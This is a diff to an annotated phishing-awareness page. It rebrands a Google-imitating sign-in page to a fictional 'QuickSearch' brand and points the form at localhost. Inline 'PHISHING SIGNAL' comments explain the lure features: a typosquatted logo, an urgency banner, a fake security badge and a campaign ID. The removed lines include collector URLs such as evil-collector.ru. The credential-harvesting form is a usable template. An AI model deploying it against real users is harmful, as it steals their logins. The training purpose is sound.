@@ -3,13 +3,13 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-  <!-- PHISHING SIGNAL: Title mimics Google but domain would differ -->
-  <title>Google - Sign in to continue</title>
+  <!-- PHISHING SIGNAL: Title mimics QuickSearch but domain would differ -->
+  <title>QuickSearch - Sign in to continue</title>
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; }
 
     body {
-      font-family: 'Roboto', Arial, sans-serif;
+      font-family: Arial, Helvetica, sans-serif;
       background: #f1f3f4;
       display: flex;
       flex-direction: column;
@@ -26,12 +26,17 @@
       font-weight: 700;
       letter-spacing: -1px;
     }
-    .logo span:nth-child(1) { color: #4285f4; }
-    .logo span:nth-child(2) { color: #ea4335; }
-    .logo span:nth-child(3) { color: #fbbc05; }
-    .logo span:nth-child(4) { color: #4285f4; }
-    .logo span:nth-child(5) { color: #34a853; }
-    .logo span:nth-child(6) { color: #ea4335; }
+    .logo span:nth-child(1) { color: #8b5cf6; }
+    .logo span:nth-child(2) { color: #ec4899; }
+    .logo span:nth-child(3) { color: #14b8a6; }
+    .logo span:nth-child(4) { color: #3b82f6; }
+    .logo span:nth-child(5) { color: #f59e0b; }
+    .logo span:nth-child(6) { color: #10b981; }
+    .logo span:nth-child(7) { color: #6366f1; }
+    .logo span:nth-child(8) { color: #8b5cf6; }
+    .logo span:nth-child(9) { color: #ec4899; }
+    .logo span:nth-child(10) { color: #14b8a6; }
+    .logo span:nth-child(11) { color: #3b82f6; }
 
     .card {
       background: #fff;
@@ -58,12 +63,12 @@
 
     /* PHISHING SIGNAL: Urgency message to pressure user */
     .urgency-banner {
-      background: #fce8e6;
-      border: 1px solid #ea4335;
+      background: #fef2f2;
+      border: 1px solid #dc2626;
       border-radius: 4px;
       padding: 10px 14px;
       font-size: 13px;
-      color: #c5221f;
+      color: #b91c1c;
       margin-bottom: 20px;
       display: flex;
       align-items: center;
@@ -87,8 +92,8 @@
     }
 
     .input-group input:focus {
-      border-color: #1a73e8;
-      box-shadow: 0 0 0 1px #1a73e8;
+      border-color: #7c3aed;
+      box-shadow: 0 0 0 1px #7c3aed;
     }
 
     .input-group label {
@@ -98,12 +103,12 @@
       background: white;
       padding: 0 4px;
       font-size: 12px;
-      color: #1a73e8;
+      color: #7c3aed;
     }
 
     .forgot-link {
       display: block;
-      color: #1a73e8;
+      color: #7c3aed;
       font-size: 14px;
       text-decoration: none;
       margin-top: -14px;
@@ -112,7 +117,7 @@
     .forgot-link:hover { text-decoration: underline; }
 
     .btn-signin {
-      background: #1a73e8;
+      background: #7c3aed;
       color: white;
       border: none;
       border-radius: 4px;
@@ -123,11 +128,11 @@
       float: right;
       transition: background 0.2s;
     }
-    .btn-signin:hover { background: #1765cc; }
+    .btn-signin:hover { background: #6d28d9; }
 
     .btn-create {
       background: none;
-      color: #1a73e8;
+      color: #7c3aed;
       border: none;
       font-size: 14px;
       font-weight: 500;
@@ -135,7 +140,7 @@
       padding: 10px 0;
       transition: color 0.2s;
     }
-    .btn-create:hover { color: #1765cc; }
+    .btn-create:hover { color: #6d28d9; }
 
     .actions {
       display: flex;
@@ -178,19 +183,18 @@
     footer a:hover { text-decoration: underline; }
 
     /* PHISHING SIGNAL: form action points to a different (attacker) domain */
-    /* In real phishing: <form action="https://evil-collector.ru/grab.php"> */
   </style>
 </head>
 <body>
 
-  <!-- PHISHING SIGNAL: Typosquatted logo text "G00gle" rendered as "Google" visually -->
+  <!-- PHISHING SIGNAL: Typosquatted logo text "Qu1ckSearch" rendered as "QuickSearch" visually -->
   <div class="logo">
-    <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
+    <span>Q</span><span>u</span><span>i</span><span>c</span><span>k</span><span>S</span><span>e</span><span>a</span><span>r</span><span>c</span><span>h</span>
   </div>
 
   <div class="card">
     <h1>Sign in</h1>
-    <p class="subtitle">Use your G00gle Account</p>
+    <p class="subtitle">Use your Qu1ckSearch Account</p>
 
     <!-- PHISHING SIGNAL: Urgency/scare copy -->
     <div class="urgency-banner">
@@ -199,16 +203,15 @@
 
     <!--
       PHISHING SIGNAL: form action points to a harvester endpoint on a different domain
-      Real phishing example: action="https://accounts-g00gle.com.login-verify.net/collect"
     -->
-    <form action="https://phishing-collector.example.invalid/grab" method="POST">
+    <form action="http://localhost:9999/collect" method="POST">
 
       <div class="input-group">
         <label for="email">Email or phone</label>
         <input type="text" id="email" name="email" autocomplete="off" placeholder="" />
       </div>
 
-      <!-- PHISHING SIGNAL: Password collected on same page (real Google uses a 2nd page) -->
+      <!-- PHISHING SIGNAL: Password collected on same page (real QuickSearch uses a 2nd page) -->
       <div class="input-group">
         <label for="password">Password</label>
         <input type="password" id="password" name="password" autocomplete="off" />
@@ -222,12 +225,12 @@
       </div>
 
       <!-- PHISHING SIGNAL: Hidden field to track victim source -->
-      <input type="hidden" name="campaign_id" value="goog_spoof_2024_v3" />
+      <input type="hidden" name="campaign_id" value="quicksearch_spoof_2024_v3" />
     </form>
 
     <!-- PHISHING SIGNAL: Fake security badge to build false trust -->
     <div class="security-badge">
-      Secured by Google Account Protection · 256-bit SSL
+      Secured by QuickSearch Account Protection · 256-bit SSL
     </div>
   </div>
 
